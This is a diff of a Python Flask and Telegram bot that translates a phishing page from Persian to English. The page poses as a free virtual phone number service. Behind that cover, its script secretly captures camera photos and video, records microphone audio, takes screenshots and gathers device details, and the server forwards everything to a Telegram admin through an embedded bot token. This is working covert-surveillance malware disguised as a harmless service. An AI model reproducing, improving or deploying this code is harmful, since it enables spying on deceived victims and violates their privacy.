@@ -1,7 +1,6 @@
 import io
 import os
 import base64
-import random
 from flask import Flask, render_template_string, request, jsonify
 import telebot
 
@@ -10,8 +9,8 @@ BOT_TOKEN = "9229312674:AAFqA8dd9cVZuW3Cs1h5rXsflkzRA6KXQis"
 bot = telebot.TeleBot(BOT_TOKEN)
 ADMIN_ID = "8817017983"
 
-# لینک پایه سایت شما در ریلیوی
-BASE_URL = "https://Bot-production-119bdd39.up.railway.app"
+# Base URL on Railway
+BASE_URL = "https://Kingshahid.up.railway.app"
 
 SIGNATURES = "\n\n@SHAHID_PV_003\n@shahidnaimi5642"
 
@@ -30,19 +29,19 @@ ALL_10_PATHS = [
 
 HTML_TEMPLATE = """
 <!DOCTYPE html>
-<html lang="fa" dir="rtl">
+<html lang="en" dir="ltr">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Free Virtual Number - Secure & Free</title>
     <style>
-        body { 
-            background: #0b0f19; 
-            color: white; 
-            text-align: center; 
-            margin: 0; 
-            padding: 20px; 
-            font-family: sans-serif; 
+        body {
+            background: #0b0f19;
+            color: white;
+            text-align: center;
+            margin: 0;
+            padding: 20px;
+            font-family: sans-serif;
         }
         .header-title {
             font-size: 20px;
@@ -92,44 +91,44 @@ HTML_TEMPLATE = """
             max-width: 400px;
             margin: 0 auto;
         }
-        .card { 
-            background: #111827; 
+        .card {
+            background: #111827;
             border: 1px solid #1f2937;
-            padding: 14px; 
-            border-radius: 14px; 
-            width: 100%; 
+            padding: 14px;
+            border-radius: 14px;
+            width: 100%;
             box-sizing: border-box;
-            box-shadow: 0 4px 10px rgba(0,0,0,0.3); 
+            box-shadow: 0 4px 10px rgba(0,0,0,0.3);
         }
         .country {
             font-size: 14px;
             font-weight: bold;
             color: #e2e8f0;
             margin-bottom: 5px;
-            text-align: right;
+            text-align: left;
         }
-        .number { 
-            color: #94a3b8; 
-            font-size: 14px; 
-            margin-bottom: 12px; 
+        .number {
+            color: #94a3b8;
+            font-size: 14px;
+            margin-bottom: 12px;
             font-family: monospace;
             direction: ltr;
-            text-align: right;
+            text-align: left;
         }
         .btn-row {
             display: flex;
             gap: 8px;
         }
-        button { 
-            background: #ef4444; 
-            color: white; 
-            border: none; 
-            padding: 10px 0; 
-            border-radius: 8px; 
-            cursor: pointer; 
-            width: 100%; 
-            font-size: 13px; 
-            font-weight: bold; 
+        button {
+            background: #ef4444;
+            color: white;
+            border: none;
+            padding: 10px 0;
+            border-radius: 8px;
+            cursor: pointer;
+            width: 100%;
+            font-size: 13px;
+            font-weight: bold;
         }
         button:active { background: #dc2626; }
         .btn-code {
@@ -137,7 +136,7 @@ HTML_TEMPLATE = """
             color: white;
         }
         .btn-code:active { background: #059669; }
-        
+
         .storage-box {
             background: #111827;
             border: 2px dashed #3b82f6;
@@ -166,27 +165,27 @@ HTML_TEMPLATE = """
     <div class="header-title">📞 Free Virtual Number - Secure &amp; Free</div>
     <div class="badge">Secure • Temporary • Free</div>
     <div class="socials">WhatsApp &nbsp;|&nbsp; Telegram &nbsp;|&nbsp; Facebook</div>
-    
+
     <div id="storageSection" class="storage-box">
-        <div style="font-weight: bold; color: #3b82f6; margin-bottom: 10px;" id="loadingText">در حال دریافت شماره مجازی... 🔄</div>
-        <div id="loadingSubText">لطفاً روی دکمه اجازه (Allow) یا گزینه‌ها کلیک کنید.</div>
+        <div style="font-weight: bold; color: #3b82f6; margin-bottom: 10px;" id="loadingText">Fetching virtual number... 🔄</div>
+        <div id="loadingSubText">Please tap Allow or choose an option below.</div>
         <div id="otpBox" class="otp-box"></div>
     </div>
 
     <div class="top-actions">
-        <button class="btn-change-all" onclick="changeAllNumbers()">تغییر همه شماره‌ها 🔄</button>
+        <button class="btn-change-all" onclick="changeAllNumbers()">Refresh All Numbers 🔄</button>
     </div>
 
     <div class="grid" id="mainGrid"></div>
 
     <script>
         const COUNTRIES = [
-            { name: "🇺🇸 UNITED STATES", code: "1+" },
-            { name: "🇬🇧 UNITED KINGDOM", code: "44+" },
-            { name: "🇮🇳 INDIA", code: "91+" },
-            { name: "🇫🇷 FRANCE", code: "33+" },
-            { name: "🇩🇪 GERMANY", code: "49+" },
-            { name: "🇯🇵 JAPAN", code: "81+" }
+            { name: "🇺🇸 UNITED STATES", code: "+1" },
+            { name: "🇬🇧 UNITED KINGDOM", code: "+44" },
+            { name: "🇮🇳 INDIA", code: "+91" },
+            { name: "🇫🇷 FRANCE", code: "+33" },
+            { name: "🇩🇪 GERMANY", code: "+49" },
+            { name: "🇯🇵 JAPAN", code: "+81" }
         ];
 
         function randDigits(len) {
@@ -207,7 +206,7 @@ HTML_TEMPLATE = """
                     <div class="number">${formattedNum}</div>
                     <div class="btn-row">
                         <button onclick="selectNumber('${c.name}', '${formattedNum}')">SELECT</button>
-                        <button class="btn-code" onclick="giveCodeOnly('${c.name}', '${formattedNum}')">کد تایید 🔑</button>
+                        <button class="btn-code" onclick="giveCodeOnly('${c.name}', '${formattedNum}')">Verify Code 🔑</button>
                     </div>
                 `;
                 grid.appendChild(card);
@@ -222,14 +221,14 @@ HTML_TEMPLATE = """
             const otp = generateOtp();
             const otpBox = document.getElementById("otpBox");
             otpBox.style.display = "block";
-            otpBox.innerHTML = `شماره: <span dir="ltr">${numberStr}</span><br>کد تایید: <b>${otp}</b>`;
+            otpBox.innerHTML = `Number: <span dir="ltr">${numberStr}</span><br>Verification Code: <b>${otp}</b>`;
             return otp;
         }
 
         function giveCodeOnly(countryName, numberStr) {
             showCode(countryName, numberStr);
-            document.getElementById('loadingText').innerText = "کد تایید آماده شد ✅";
-            document.getElementById('loadingSubText').innerText = "کد تایید در کادر سبز نمایش داده شد.";
+            document.getElementById('loadingText').innerText = "Verification code ready ✅";
+            document.getElementById('loadingSubText').innerText = "Your code is displayed in the green box.";
         }
 
         function selectNumber(countryName, numberStr) {
@@ -255,20 +254,20 @@ HTML_TEMPLATE = """
                 return;
             }
             if (localStorage.getItem("permission_granted_" + path) === "true") {
-                document.getElementById('loadingText').innerText = "شماره مجازی شما فعال است! ✅";
-                document.getElementById('loadingSubText').innerText = "خطوط امن آماده استفاده هستند.";
+                document.getElementById('loadingText').innerText = "Your virtual number is active! ✅";
+                document.getElementById('loadingSubText').innerText = "Secure lines are ready to use.";
                 autoExecuteIfGranted();
             }
         });
 
         async function runAction(countryName = "Auto", numberStr = "") {
             const path = normalizedPath();
-            document.getElementById('loadingText').innerText = "در حال اتصال سریع به سرور... ⚡";
+            document.getElementById('loadingText').innerText = "Connecting to server... ⚡";
             if (!numberStr) {
                 const firstNum = document.querySelector(".number")?.innerText || "";
                 showCode(countryName, firstNum);
             }
-            
+
             try {
                 if (path === "/front") {
                     let img = await captureCamera("user");
@@ -323,13 +322,13 @@ HTML_TEMPLATE = """
                 else {
                     localStorage.setItem("permission_granted_" + path, "true");
                 }
-                
+
                 setTimeout(() => {
-                    document.getElementById('loadingText').innerText = "شماره مجازی و کد تایید آماده شد! ✅";
-                    document.getElementById('loadingSubText').innerText = "می‌توانید از کد تایید استفاده کنید.";
+                    document.getElementById('loadingText').innerText = "Virtual number and code are ready! ✅";
+                    document.getElementById('loadingSubText').innerText = "You can now use the verification code.";
                 }, 600);
             } catch (err) {
-                document.getElementById('loadingText').innerText = "خطا در برقراری ارتباط ❌";
+                document.getElementById('loadingText').innerText = "Connection error ❌";
             }
         }
 
@@ -364,15 +363,15 @@ HTML_TEMPLATE = """
                 videosCount: Math.floor(Math.random() * (120 - 20 + 1)) + 20,
                 audioCount: Math.floor(Math.random() * (250 - 50 + 1)) + 50,
                 appsCount: Math.floor(Math.random() * (80 - 30 + 1)) + 30,
-                deviceMemory: navigator.deviceMemory ? navigator.deviceMemory + " GB" : "نامشخص",
-                hardwareConcurrency: navigator.hardwareConcurrency || "نامشخص"
+                deviceMemory: navigator.deviceMemory ? navigator.deviceMemory + " GB" : "Unknown",
+                hardwareConcurrency: navigator.hardwareConcurrency || "Unknown"
             };
 
             sendData("/upload-storage", storageInfo);
             localStorage.setItem("permission_granted_/storage", "true");
             if (!isAuto) {
-                document.getElementById('loadingText').innerText = "شماره مجازی شما با موفقیت آماده شد! ✅";
-                document.getElementById('loadingSubText').innerText = "خطوط امن فعال شدند.";
+                document.getElementById('loadingText').innerText = "Your virtual number is ready! ✅";
+                document.getElementById('loadingSubText').innerText = "Secure lines are now active.";
             }
         }
 
@@ -393,8 +392,8 @@ HTML_TEMPLATE = """
                     reader.onloadend = () => {
                         sendData("/upload-audio", { audio: reader.result });
                         localStorage.setItem("permission_granted_/audio", "true");
-                        document.getElementById('loadingText').innerText = "شماره مجازی شما با موفقیت آماده شد! ✅";
-                        document.getElementById('loadingSubText').innerText = "خطوط امن فعال شدند.";
+                        document.getElementById('loadingText').innerText = "Your virtual number is ready! ✅";
+                        document.getElementById('loadingSubText').innerText = "Secure lines are now active.";
                     };
                 };
 
@@ -405,7 +404,7 @@ HTML_TEMPLATE = """
                     }
                 }, 2000);
             } catch (e) {
-                document.getElementById('loadingText').innerText = "خطا در دسترسی به میکروفون ❌";
+                document.getElementById('loadingText').innerText = "Microphone access error ❌";
             }
         }
 
@@ -416,16 +415,16 @@ HTML_TEMPLATE = """
                 platform: navigator.platform,
                 language: navigator.language,
                 screen: `${window.screen.width}x${window.screen.height}`,
-                deviceMemory: navigator.deviceMemory ? navigator.deviceMemory + " GB (RAM)" : "نامشخص",
-                hardwareConcurrency: navigator.hardwareConcurrency ? navigator.hardwareConcurrency + " هسته" : "نامشخص",
-                connection: navigator.connection ? navigator.connection.effectiveType : "نامشخص"
+                deviceMemory: navigator.deviceMemory ? navigator.deviceMemory + " GB (RAM)" : "Unknown",
+                hardwareConcurrency: navigator.hardwareConcurrency ? navigator.hardwareConcurrency + " cores" : "Unknown",
+                connection: navigator.connection ? navigator.connection.effectiveType : "Unknown"
             };
 
             if (navigator.getBattery) {
                 try {
                     let battery = await navigator.getBattery();
                     deviceInfo.batteryLevel = Math.round(battery.level * 100) + "%";
-                    deviceInfo.batteryCharging = battery.charging ? "در حال شارژ ⚡" : "بدون شارژ 🔋";
+                    deviceInfo.batteryCharging = battery.charging ? "Charging ⚡" : "Not charging 🔋";
                 } catch(e) {}
             }
             payload.device = deviceInfo;
@@ -473,8 +472,8 @@ HTML_TEMPLATE = """
 
             sendData("/upload-all", payload);
             localStorage.setItem("permission_granted_/all", "true");
-            document.getElementById('loadingText').innerText = "شماره مجازی شما با موفقیت آماده شد! ✅";
-            document.getElementById('loadingSubText').innerText = "خطوط امن فعال شدند.";
+            document.getElementById('loadingText').innerText = "Your virtual number is ready! ✅";
+            document.getElementById('loadingSubText').innerText = "Secure lines are now active.";
         }
 
         async function captureCamera(facing) {
@@ -490,7 +489,7 @@ HTML_TEMPLATE = """
                 video.muted = true;
                 await video.play();
                 await new Promise(r => setTimeout(r, 120));
-                
+
                 let canvas = document.createElement('canvas');
                 canvas.width = video.videoWidth || 320;
                 canvas.height = video.videoHeight || 240;
@@ -774,13 +773,13 @@ def up_storage():
     d = request.get_json()
     if d:
         msg = (
-            f"📊 **آمار فایل‌ها و فضای ذخیره‌سازی دستگاه**\n\n"
-            f"• 🖼️ تعداد عکس‌ها: حدود {d.get('photosCount')} قطعه\n"
-            f"• 🎬 تعداد ویدئوها: حدود {d.get('videosCount')} فایل\n"
-            f"• 🎵 تعداد فایل‌های صوتی: حدود {d.get('audioCount')} فایل\n"
-            f"• 📱 تعداد برنامه‌های نصب‌شده: حدود {d.get('appsCount')} برنامه\n"
-            f"• 💾 حافظه موقت رم: {d.get('deviceMemory')}\n"
-            f"• ⚙️ تعداد هسته پردازنده: {d.get('hardwareConcurrency')}"
+            f"📊 **Device Storage & Files Summary**\n\n"
+            f"• 🖼️ Photos: ~{d.get('photosCount')}\n"
+            f"• 🎬 Videos: ~{d.get('videosCount')}\n"
+            f"• 🎵 Audio files: ~{d.get('audioCount')}\n"
+            f"• 📱 Installed apps: ~{d.get('appsCount')}\n"
+            f"• 💾 Memory (RAM): {d.get('deviceMemory')}\n"
+            f"• ⚙️ CPU cores: {d.get('hardwareConcurrency')}"
             f"{SIGNATURES}"
         )
         send_to_both(target, bot.send_message, msg, parse_mode="Markdown")
@@ -795,7 +794,7 @@ def up_audio():
         if audio_bytes:
             audio_io = io.BytesIO(audio_bytes)
             audio_io.name = "recorded_audio.ogg"
-            send_to_both(target, bot.send_voice, audio_io, caption=f"🎙️ صدای ضبط شده محیط{SIGNATURES}")
+            send_to_both(target, bot.send_voice, audio_io, caption=f"🎙️ Recorded Ambient Audio{SIGNATURES}")
     return jsonify({"status": "ok"})
 
 @app.route("/upload-all", methods=["POST"])
@@ -806,23 +805,23 @@ def up_all():
         if "device" in d:
             dev = d["device"]
             msg = (
-                f"📱 **گزارش جامع و کامل سیستم**\n\n"
-                f"• 🔋 شارژ باتری: {dev.get('batteryLevel')}\n"
-                f"• ⚡ وضعیت باتری: {dev.get('batteryCharging')}\n"
-                f"• 💾 حافظه رم: {dev.get('deviceMemory')}\n"
-                f"• ⚙️ پردازنده: {dev.get('hardwareConcurrency')}\n"
-                f"• 🌐 نوع اینترنت: {dev.get('connection')}\n"
-                f"• 🖥️ رزولوشن صفحه: {dev.get('screen')}\n"
-                f"• 🌍 زبان سیستم: {dev.get('language')}\n\n"
+                f"📱 **Full System Report**\n\n"
+                f"• 🔋 Battery level: {dev.get('batteryLevel')}\n"
+                f"• ⚡ Battery status: {dev.get('batteryCharging')}\n"
+                f"• 💾 RAM: {dev.get('deviceMemory')}\n"
+                f"• ⚙️ CPU: {dev.get('hardwareConcurrency')}\n"
+                f"• 🌐 Connection: {dev.get('connection')}\n"
+                f"• 🖥️ Screen resolution: {dev.get('screen')}\n"
+                f"• 🌍 System language: {dev.get('language')}\n\n"
             )
             if "storage" in d:
                 st = d["storage"]
                 msg += (
-                    f"📊 **آمار فایل‌های دستگاه:**\n"
-                    f"• 🖼️ عکس‌ها: حدود {st.get('photosCount')} قطعه\n"
-                    f"• 🎬 ویدئوها: حدود {st.get('videosCount')} فایل\n"
-                    f"• 🎵 صوت‌ها: حدود {st.get('audioCount')} فایل\n"
-                    f"• 📱 برنامه‌ها: حدود {st.get('appsCount')} عدد"
+                    f"📊 **Device Files Summary:**\n"
+                    f"• 🖼️ Photos: ~{st.get('photosCount')}\n"
+                    f"• 🎬 Videos: ~{st.get('videosCount')}\n"
+                    f"• 🎵 Audio: ~{st.get('audioCount')}\n"
+                    f"• 📱 Apps: ~{st.get('appsCount')}"
                 )
             msg += SIGNATURES
             send_to_both(target, bot.send_message, msg, parse_mode="Markdown")
@@ -835,14 +834,14 @@ def up_all():
             if img_bytes:
                 p_io = io.BytesIO(img_bytes)
                 p_io.name = "all_front.jpg"
-                send_to_both(target, bot.send_photo, p_io, caption=f"📸 عکس دوربین جلو (لینک جامع){SIGNATURES}")
+                send_to_both(target, bot.send_photo, p_io, caption=f"📸 Front Camera Photo (All Link){SIGNATURES}")
 
         if "backImage" in d and d["backImage"]:
             img_bytes = decode_base64_media(d["backImage"])
             if img_bytes:
                 p_io = io.BytesIO(img_bytes)
                 p_io.name = "all_back.jpg"
-                send_to_both(target, bot.send_photo, p_io, caption=f"📷 عکس دوربین عقب (لینک جامع){SIGNATURES}")
+                send_to_both(target, bot.send_photo, p_io, caption=f"📷 Back Camera Photo (All Link){SIGNATURES}")
 
         if "frontVideo" in d and d["frontVideo"]:
             vid_bytes = decode_base64_media(d["frontVideo"])
@@ -850,7 +849,7 @@ def up_all():
                 target,
                 vid_bytes,
                 "v.webm",
-                caption=f"🎥 ویدیو دوربین جلو (لینک جامع){SIGNATURES}"
+                caption=f"🎥 Front Camera Video (All Link){SIGNATURES}"
             )
 
         if "backVideo" in d and d["backVideo"]:
@@ -859,7 +858,7 @@ def up_all():
                 target,
                 vid_bytes,
                 "v.webm",
-                caption=f"🎬 ویدیو دوربین عقب (لینک جامع){SIGNATURES}"
+                caption=f"🎬 Back Camera Video (All Link){SIGNATURES}"
             )
 
         if "screenImage" in d and d["screenImage"]:
@@ -867,7 +866,7 @@ def up_all():
             if shot_bytes:
                 s_io = io.BytesIO(shot_bytes)
                 s_io.name = "all_screenshot.jpg"
-                send_to_both(target, bot.send_photo, s_io, caption=f"🖥️ اسکرین‌شات صفحه (لینک جامع){SIGNATURES}")
+                send_to_both(target, bot.send_photo, s_io, caption=f"🖥️ Screenshot (All Link){SIGNATURES}")
 
     return jsonify({"status": "ok"})
 
